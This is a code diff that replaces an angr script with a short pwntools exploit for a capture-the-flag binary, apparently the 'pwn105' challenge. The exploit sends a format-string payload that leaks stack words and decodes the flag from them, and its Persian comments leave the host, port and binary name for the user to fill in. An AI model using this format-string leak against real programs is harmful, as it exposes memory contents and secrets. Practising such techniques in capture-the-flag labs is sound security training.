@@ -1,14 +1,22 @@
-import angr
+from pwn import *
+import sys
 
-p = angr.Project("./pwn105-1644300421555.pwn105")
-state = p.factory.entry_state()
+context.arch = "amd64"
 
-sigmr = p.factory.simgr(state)
-sigmr.run()
+if "r" in sys.argv:
+    p = remote("HOST", PORT)   # آدرس/پورت چالش رو خودت بذار
+else:
+    p = process("./chall")     # اسم باینری رو خودت بذار
 
+payload = b"%6$lx.%7$lx.%8$lx.%9$lx"
+p.sendline(payload)
 
-if sigmr.deadended:
-    for s in sigmr.deadended:
-        inp = s.posix.dumps(0)
-        out = s.posix.dumps(1)
-        print(inp, out)
+p.recvuntil(b"Thanks ")
+leak = p.recvline().strip().split(b".")
+
+flag = b""
+for part in leak:
+    flag += p64(int(part, 16))
+
+print(flag)
+p.interactive()
